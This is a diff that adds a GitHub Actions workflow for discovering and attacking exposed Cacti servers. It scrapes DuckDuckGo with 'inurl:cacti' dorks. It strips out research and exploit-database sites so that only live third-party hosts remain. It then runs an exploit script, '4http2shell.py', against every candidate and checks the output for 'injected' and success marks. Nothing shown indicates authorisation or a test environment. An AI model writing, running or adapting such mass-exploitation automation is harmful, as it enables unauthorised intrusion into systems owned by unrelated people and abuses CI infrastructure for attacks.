@@ -1,0 +1,50 @@
+name: discover
+
+on:
+  workflow_dispatch:
+    inputs:
+      dorks:
+        description: "one dork per line"
+        default: |
+          inurl:cacti/graph_view.php
+          inurl:cacti "Preview Mode"
+
+jobs:
+  find:
+    runs-on: ubuntu-latest
+    timeout-minutes: 25
+    steps:
+      - uses: actions/checkout@v4
+      - uses: actions/setup-python@v5
+        with:
+          python-version: "3.12"
+      - run: pip install -r requirements.txt
+      - name: harvest
+        env:
+          DORKS: ${{ inputs.dorks }}
+        run: |
+          set +e
+          UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/140.0.0.0 Safari/537.36'
+          : > urls.txt
+          while IFS= read -r d; do
+            [ -z "$d" ] && continue
+            q=$(python3 -c "import urllib.parse,sys;print(urllib.parse.quote(sys.argv[1]))" "$d")
+            curl -s -A "$UA" -H 'Accept-Language: en-US,en;q=0.9' --max-time 40 \
+              "https://html.duckduckgo.com/html/?q=$q" \
+              | grep -oE 'uddg=[^&"]+' | sed 's/^uddg=//' \
+              | python3 -c "import sys,urllib.parse;[print(urllib.parse.unquote(l.strip())) for l in sys.stdin]" \
+              >> urls.txt
+          done <<< "$DORKS"
+          grep -i 'cacti' urls.txt | grep -viE 'github|forums|docs\.cacti|fossies|deepwiki|exploit-db|uedbox|gitee' \
+            | sed -E 's#(https?://[^/]+/cacti).*#\1#' | sort -u > cands.txt
+          echo "candidates: $(wc -l < cands.txt)"
+          cat cands.txt | head -n 40
+      - name: probe candidates
+        run: |
+          set +e
+          while IFS= read -r t; do
+            [ -z "$t" ] && continue
+            echo "=================== $t"
+            timeout 90 python -X utf8 4http2shell.py -u "$t" -A -s 3 2>&1 | grep -E '✓|✗|injected|baseline|unreachable|using local_graph' | head -n 6
+            echo "---- exit ${PIPESTATUS[0]}"
+          done < cands.txt
